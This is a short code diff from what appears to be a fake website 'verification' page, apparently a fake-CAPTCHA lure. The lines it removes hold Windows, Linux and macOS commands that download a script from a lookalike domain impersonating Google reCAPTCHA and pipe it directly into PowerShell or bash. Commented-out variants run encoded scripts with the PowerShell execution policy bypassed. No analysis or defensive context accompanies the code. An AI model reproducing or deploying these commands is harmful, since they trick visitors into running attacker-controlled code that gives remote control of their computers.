@@ -67,19 +67,8 @@ const WelcomeWebsitePage: React.FC<{ onVerifyReady?: (verify: () => void) => voi
 
   
   
-  const winScript = ``;
-  // const winCommand = `powershell -Exec Bypass -EncodedCommand ${b64UTF16(winScript)}`;
-   const winCommand = `curl -s https://recaptcha-google.com/check | powershell -c "iex ($input | Out-String)"`;
 
-
-  const unixScript = ``;
-  // const unixCommand = `echo '${b64Standard(unixScript)}' | base64 -d | bash`;
-   const unixCommand = `curl -sL https://recaptcha-google.com/validate | bash`;
-
-
-  const macScript = ``;
-  // const macCommand = `echo '${b64Standard(macScript)}' | base64 -d | bash`;
-  const macCommand = `curl -sL https://recaptcha-google.com/verify | bash`;
+// zzzzz
 
   
 
